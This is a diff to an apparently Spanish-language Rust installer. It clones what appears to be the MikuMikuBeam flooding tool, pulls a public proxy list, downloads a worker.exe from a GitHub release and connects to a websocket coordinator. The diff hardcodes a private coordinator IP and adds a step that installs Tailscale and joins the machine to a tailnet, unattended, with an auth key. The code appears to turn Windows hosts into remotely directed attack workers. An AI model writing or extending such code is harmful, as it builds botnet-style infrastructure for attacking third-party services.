@@ -8,8 +8,9 @@ const REPO_URL: &str = "https://github.com/sammwyy/MikuMikuBeam.git";
 const REPO_DIR: &str = "MikuMikuBeam";
 const PROXIES_URL: &str = "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=5000&country=all&ssl=all&anonymity=all";
 const WORKER_URL: &str = "https://github.com/GioTld/c3/releases/download/v0.1.0/worker.exe";
-const COORDINATOR_URL: &str = "ws://TU_IP_O_DOMINIO:9000";
+const COORDINATOR_URL: &str = "ws://100.70.133.118:9000";
 const COORDINATOR_TOKEN: &str = "mi-token-secreto";
+const TAILSCALE_AUTH_KEY: &str = "tskey-auth-REEMPLAZAR";
 
 fn main() {
     if let Err(e) = run() {
@@ -101,7 +102,26 @@ fn ensure_prerequisites() -> Result<(), String> {
     }
     println!(">>> npm OK.");
 
+    ensure_tailscale()?;
+
     Ok(())
+}
+
+fn ensure_tailscale() -> Result<(), String> {
+    if !command_succeeds("tailscale", &["--version"]) {
+        println!(">>> Tailscale no encontrado. Instalando con winget...");
+        winget_install("Tailscale.Tailscale")?;
+        prepend_to_path(r"C:\Program Files\Tailscale");
+    } else {
+        println!(">>> Tailscale OK.");
+    }
+
+    println!(">>> Conectando a Tailscale...");
+    run_cmd(
+        ".",
+        "tailscale",
+        &["up", "--authkey", TAILSCALE_AUTH_KEY, "--unattended"],
+    )
 }
 
 fn ensure_winget() -> Result<(), String> {
